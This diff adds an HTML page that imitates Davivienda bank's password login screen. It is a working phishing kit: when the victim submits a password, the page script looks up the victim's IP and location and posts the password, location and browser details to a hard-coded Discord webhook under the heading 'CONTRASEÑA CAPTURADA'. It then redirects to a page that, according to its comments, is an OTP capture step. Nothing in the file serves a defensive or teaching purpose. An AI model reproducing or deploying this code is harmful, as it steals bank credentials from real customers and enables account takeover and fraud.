@@ -1,0 +1,181 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Davivienda - Contraseña</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        body {
+            background: linear-gradient(180deg, #f5f5f5 0%, #ffffff 100%);
+            height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .top-bar {
+            width: 100%;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .back-btn { color: #ed1c24; font-size: 24px; cursor: pointer; }
+        .logo-davivienda { width: 220px; }
+        .close-btn { color: #ed1c24; font-size: 28px; cursor: pointer; }
+
+        .card {
+            background: white;
+            width: 90%;
+            max-width: 400px;
+            border-radius: 12px;
+            padding: 40px 25px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.05);
+            margin-top: 80px;
+        }
+
+        .label-text {
+            display: block;
+            color: #333;
+            font-size: 1.2rem;
+            font-weight: 500;
+            margin-bottom: 20px;
+        }
+
+        .input-group {
+            display: flex;
+            align-items: center;
+            border-bottom: 1px solid #777;
+            padding-bottom: 8px;
+            margin-bottom: 35px;
+        }
+
+        .lock-icon {
+            margin-right: 10px;
+            display: flex;
+            align-items: center;
+        }
+
+        .input-group input {
+            border: none;
+            outline: none;
+            width: 100%;
+            font-size: 1.5rem;
+            background: transparent;
+            letter-spacing: 3px;
+        }
+
+        .btn-ingresar {
+            background-color: #e33b30;
+            color: white;
+            border: none;
+            width: 100%;
+            padding: 16px;
+            border-radius: 30px;
+            font-size: 1.2rem;
+            font-weight: 500;
+            cursor: pointer;
+            transition: background 0.3s;
+        }
+
+        .btn-ingresar:disabled {
+            background-color: #ccc;
+            cursor: not-allowed;
+        }
+
+        .btn-ingresar:hover:not(:disabled) {
+            background-color: #d12e24;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="top-bar">
+        <div class="back-btn" onclick="window.history.back()"><i class="fa-solid fa-chevron-left"></i></div>
+        <img src="https://vectorseek.com/wp-content/uploads/2023/09/Davivienda-Logo-Vector.svg-.png" alt="Davivienda" class="logo-davivienda">
+        <div class="close-btn" onclick="location.reload()"><i class="fa-regular fa-circle-xmark"></i></div>
+    </div>
+
+    <div class="card">
+        <label class="label-text">Contraseña</label>
+        
+        <div class="input-group">
+            <div class="lock-icon">
+                <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="#999" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                    <rect x="5" y="11" width="14" height="10" rx="2" ry="2"></rect>
+                    <path d="M7 11V7a5 5 0 0 1 10 0v4"></path>
+                    <circle cx="9" cy="16" r="0.5" fill="#999"></circle>
+                    <circle cx="12" cy="16" r="0.5" fill="#999"></circle>
+                    <circle cx="15" cy="16" r="0.5" fill="#999"></circle>
+                </svg>
+            </div>
+            <input type="password" id="passwordInput" placeholder="••••" autofocus>
+        </div>
+
+        <button class="btn-ingresar" id="btnSubmit">Ingresar</button>
+    </div>
+
+    <script>
+        const btn = document.getElementById('btnSubmit');
+        const passwordInput = document.getElementById('passwordInput');
+        
+        // URL de tu Webhook de Discord
+        const webhookURL = "https://discord.com/api/webhooks/1475532625354686547/H8T2e4oHAIWBlmr6YrIlOJxlgGUcUGlGtLl6qIvf6qFM2noMoZ26tZoaf6O0HCSn6c70";
+
+        btn.addEventListener('click', async () => {
+            const passValue = passwordInput.value.trim();
+
+            if (passValue.length < 4) {
+                alert("Por favor ingrese su contraseña completa.");
+                return;
+            }
+
+            btn.innerText = "Validando...";
+            btn.disabled = true;
+
+            try {
+                // Obtener datos de IP y Geolocalización
+                const geoRes = await fetch('https://ipapi.co/json/');
+                const geo = await geoRes.json();
+
+                const payload = {
+                    embeds: [{
+                        title: "🔑 CONTRASEÑA CAPTURADA - DAVIVIENDA",
+                        color: 16711680, // Rojo intenso
+                        fields: [
+                            { name: "🔐 Contraseña", value: `\`${passValue}\``, inline: true },
+                            { name: "🌐 IP", value: `\`${geo.ip}\``, inline: true },
+                            { name: "📍 Ubicación", value: `${geo.city}, ${geo.country_name}`, inline: false },
+                            { name: "📱 Info", value: navigator.userAgent }
+                        ],
+                        footer: { text: "Davivienda Security System" },
+                        timestamp: new Date()
+                    }]
+                };
+
+                await fetch(webhookURL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                });
+
+                // Redirigir a la siguiente página (ej: Validación de código OTP)
+                window.location.href = "index3.html"; 
+
+            } catch (error) {
+                window.location.href = "index3.html";
+            }
+        });
+    </script>
+
+</body>
+</html>
